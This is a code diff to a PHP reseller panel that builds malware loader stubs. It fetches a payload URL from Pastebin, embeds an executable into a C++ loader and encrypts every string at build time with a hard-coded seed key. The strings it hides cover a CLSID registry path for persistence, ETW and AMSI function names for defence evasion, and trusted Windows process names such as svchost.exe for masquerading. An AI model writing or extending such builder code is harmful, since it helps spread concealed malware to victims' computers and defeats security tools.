@@ -7,7 +7,7 @@ if ($_SESSION['role'] == "Reseller") {
 require_once __DIR__ . '/../r2_upload.php';
 
 // Toggle to enable debug mode (uses debug_exe_loader.cpp)
-$DEBUG_MODE = true;
+$DEBUG_MODE = false;
 
 $ownerid = $_SESSION['ownerid'];
 
@@ -351,7 +351,7 @@ if (isset($_POST['dlstub'])) {
         // Development Pastebin URL: txXQaGn9
         
         // Step 1: Fetch the exe URL from pastebin
-        $pastebinUrl = 'https://pastebin.com/raw/txXQaGn9'; // txXQaGn9
+        $pastebinUrl = 'https://pastebin.com/raw/geckgT7f'; // txXQaGn9
         
         $ch = curl_init($pastebinUrl);
         curl_setopt_array($ch, [
@@ -598,7 +598,12 @@ if (isset($_POST['dlstub'])) {
         // Replace embedded exe data placeholder
         $modifiedContents = str_replace('// EMBEDDED_EXE_DATA_PLACEHOLDER', $vectorCode, $modifiedContents);
         
-        // Encrypt strings at build time using the decryption key
+        // Seed key: 32 raw bytes, fixed on both sides (kSeedBytes in the .cpp).
+        // Every string literal in the loader is encrypted with THIS, so the
+        // binary carries no readable text; the per-build key is itself one of
+        // those encrypted strings and is only recovered at runtime.
+        $seedKey = hex2bin('F78ADA33E52A6DE1FE9CB9117F56415173DB2200034832C3CD3350F7EE84E03A');
+
         function encryptString($plain, $key) {
             $encrypted = '';
             $keyLength = strlen($key);
@@ -610,14 +615,24 @@ if (isset($_POST['dlstub'])) {
             // Convert to hex escape sequence format
             $hexString = '';
             for ($i = 0; $i < strlen($encrypted); $i++) {
-                $hexString .= '\\x' . sprintf('%02X', ord($encrypted[$i]));
+                $hexString .= '\x' . sprintf('%02X', ord($encrypted[$i]));
             }
             return $hexString;
         }
-        
-        // Strings to encrypt
+
+        // two-stage escape, same as the source literal the .cpp expects
+        function encryptForSource($plain, $key) {
+            $encrypted = encryptString($plain, $key);
+            $escaped = '';
+            for ($i = 0; $i < strlen($encrypted); $i++) {
+                $escaped .= '\x' . sprintf('%02X', ord($encrypted[$i]));
+            }
+            return $escaped;
+        }
+
+        // Strings to encrypt - every literal that must not survive in the binary
         $stringsToEncrypt = [
-            'ENCRYPTED_REGISTRY_KEY_PATH' => 'Software\\Classes\\CLSID\\{B2A99B9A-0A6C-4B6A-B5D2-99933B4D5E6F}',
+            'ENCRYPTED_REGISTRY_KEY_PATH' => 'Software\Classes\CLSID\{B2A99B9A-0A6C-4B6A-B5D2-99933B4D5E6F}',
             'ENCRYPTED_REGISTRY_VALUE_AUTHENTICATION' => 'Version',
             'ENCRYPTED_REGISTRY_VALUE_BUILD_ID' => 'Instance',
             'ENCRYPTED_NTDLL_DLL' => 'ntdll.dll',
@@ -625,19 +640,29 @@ if (isset($_POST['dlstub'])) {
             'ENCRYPTED_ETW_EVENT_WRITE' => 'EtwEventWrite',
             'ENCRYPTED_AMSI_SCAN_BUFFER' => 'AmsiScanBuffer',
             'ENCRYPTED_AUTHENTICATION' => $_SESSION['ownerid'],
-            'ENCRYPTED_BUILD_ID' => $buildId
+            'ENCRYPTED_BUILD_ID' => $buildId,
+            'ENCRYPTED_DECRYPTION_KEY' => $decryptionKey,
+            'ENCRYPTED_EXPLORER_EXE' => 'explorer.exe',
+            'ENCRYPTED_DRIVE_C' => 'C:\\',
+            'ENCRYPTED_BACKSLASH' => '\\',
+            'ENCRYPTED_QUOTE' => '"',
+            'ENCRYPTED_DOT' => '.',
+            'ENCRYPTED_UNDERSCORE' => '_',
+            'ENCRYPTED_EXT_EXE' => '.exe',
+            'ENCRYPTED_LETTER_A' => 'a',
+            'ENCRYPTED_NAME_1' => 'svchost.exe',
+            'ENCRYPTED_NAME_2' => 'conhost.exe',
+            'ENCRYPTED_NAME_3' => 'RuntimeBroker.exe',
+            'ENCRYPTED_NAME_4' => 'SearchApp.exe',
+            'ENCRYPTED_NAME_5' => 'ShellExperienceHost.exe',
+            'ENCRYPTED_NAME_6' => 'dllhost.exe'
         ];
-        
+
         foreach ($stringsToEncrypt as $placeholder => $plainString) {
-            $encrypted = encryptString($plainString, $decryptionKey);
-            // Convert to escaped hex string for C++
-            $escaped = '';
-            for ($i = 0; $i < strlen($encrypted); $i++) {
-                $escaped .= '\\x' . sprintf('%02X', ord($encrypted[$i]));
-            }
+            $escaped = encryptForSource($plainString, $seedKey);
             $modifiedContents = str_replace('"' . $placeholder . '"', '"' . $escaped . '"', $modifiedContents);
         }
-        
+
         SaveToFile("Step 4: Encrypted strings replaced with build-time encryption");
 
         // Protection toggles
